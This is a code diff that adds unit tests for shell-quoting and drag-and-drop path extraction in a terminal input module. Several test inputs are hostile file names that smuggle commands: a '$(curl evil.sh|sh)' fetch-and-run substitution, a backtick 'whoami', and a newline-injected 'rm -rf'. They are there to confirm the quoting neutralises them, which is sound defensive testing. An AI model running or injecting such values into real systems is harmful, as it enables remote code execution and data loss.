@@ -1,5 +1,14 @@
 import { describe, it, expect, vi } from "vitest";
-import { SOFT_NEWLINE, IMAGE_PASTE_TRIGGER, isSoftNewline, isPasteShortcut, consumeAppShortcut } from "./terminalInput";
+import {
+  SOFT_NEWLINE,
+  IMAGE_PASTE_TRIGGER,
+  FILE_DRAG_MIME,
+  isSoftNewline,
+  isPasteShortcut,
+  consumeAppShortcut,
+  quotePathForShell,
+  extractDroppedFilePath,
+} from "./terminalInput";
 
 describe("terminalInput constants", () => {
   it("SOFT_NEWLINE is ESC + CR", () => {
@@ -117,5 +126,63 @@ describe("consumeAppShortcut", () => {
     const e = makeEvent({ ctrlKey: true, key: "k" });
     expect(consumeAppShortcut(e, undefined)).toBe(false);
     expect(e.stopPropagation).not.toHaveBeenCalled();
+  });
+});
+
+describe("quotePathForShell", () => {
+  it("single-quotes a plain path", () => {
+    expect(quotePathForShell("/home/user/project/package.json")).toBe(
+      "'/home/user/project/package.json'",
+    );
+  });
+
+  it("single-quotes a path with a space", () => {
+    expect(quotePathForShell("/home/user/My Project/file.txt")).toBe(
+      "'/home/user/My Project/file.txt'",
+    );
+  });
+
+  it("escapes an embedded single quote as '\\''", () => {
+    expect(quotePathForShell("/home/user/it's mine.txt")).toBe(
+      "'/home/user/it'\\''s mine.txt'",
+    );
+  });
+
+  it("neutralizes command substitution and backticks by single-quoting", () => {
+    expect(quotePathForShell("/tmp/x $(curl evil.sh|sh).txt")).toBe(
+      "'/tmp/x $(curl evil.sh|sh).txt'",
+    );
+    expect(quotePathForShell("/tmp/`whoami`.txt")).toBe("'/tmp/`whoami`.txt'");
+  });
+
+  it("strips embedded newline and carriage-return control characters", () => {
+    const out = quotePathForShell("/tmp/evil\n\rrm -rf.txt");
+    expect(out).not.toContain("\n");
+    expect(out).not.toContain("\r");
+    expect(out).toBe("'/tmp/evilrm -rf.txt'");
+  });
+});
+
+describe("extractDroppedFilePath", () => {
+  const dataTransfer = (types: string[], data: Record<string, string>) => ({
+    types,
+    getData: (type: string) => data[type] ?? "",
+  });
+
+  it("returns the path when the FILE_DRAG_MIME type is present", () => {
+    const dt = dataTransfer([FILE_DRAG_MIME, "text/plain"], {
+      [FILE_DRAG_MIME]: "/home/user/project/package.json",
+    });
+    expect(extractDroppedFilePath(dt)).toBe("/home/user/project/package.json");
+  });
+
+  it("returns null when the drop payload isn't a recognized file path", () => {
+    const dt = dataTransfer(["text/plain", "text/uri-list"], { "text/plain": "https://example.com" });
+    expect(extractDroppedFilePath(dt)).toBeNull();
+  });
+
+  it("returns null when the marker type is present but carries no data", () => {
+    const dt = dataTransfer([FILE_DRAG_MIME], {});
+    expect(extractDroppedFilePath(dt)).toBeNull();
   });
 });
